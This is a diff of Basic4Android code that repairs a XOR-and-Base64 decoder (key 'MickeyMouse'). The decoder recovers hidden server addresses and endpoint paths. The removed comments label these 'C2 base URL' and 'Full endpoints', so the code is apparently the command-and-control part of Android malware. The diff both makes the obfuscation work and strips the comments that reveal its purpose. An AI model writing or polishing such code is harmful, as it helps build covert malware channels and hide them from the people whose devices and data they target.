@@ -13,19 +13,22 @@ Sub Process_Globals
 	Private Const KEY As String = "MickeyMouse"
 End Sub
 
+' B4A: Dim a(n) => indices 0..n (n+1 elements). Fill only 0..raw.Length-1.
 Private Sub XorDecode(enc As String) As String
 	Dim su As StringUtils
 	Dim raw() As Byte = su.DecodeBase64(enc)
 	Dim keyb() As Byte = KEY.GetBytes("UTF-8")
-	Dim out(raw.Length - 1) As Byte
+	Dim n As Int = raw.Length
+	If n = 0 Then Return ""
+	Dim out(n) As Byte
 	Dim i As Int
-	For i = 0 To raw.Length - 1
-		out(i) = Bit.Xor(raw(i), keyb(i Mod keyb.Length))
+	Dim ki As Int = keyb.Length
+	For i = 0 To n - 1
+		out(i) = Bit.Xor(raw(i), keyb(i Mod ki))
 	Next
-	Return BytesToString(out, 0, out.Length, "UTF-8")
+	Return BytesToString(out, 0, n, "UTF-8")
 End Sub
 
-' C2 base URL (https://host/)
 Public Sub GetLink As String
 	Return XorDecode(ENC_BASE)
 End Sub
@@ -42,7 +45,6 @@ Public Sub PathLinkTxt As String
 	Return XorDecode(ENC_LINK)
 End Sub
 
-' Full endpoints
 Public Sub UrlReceived(sudoport As String) As String
 	Return GetLink & "/" & sudoport & PathReceived
 End Sub
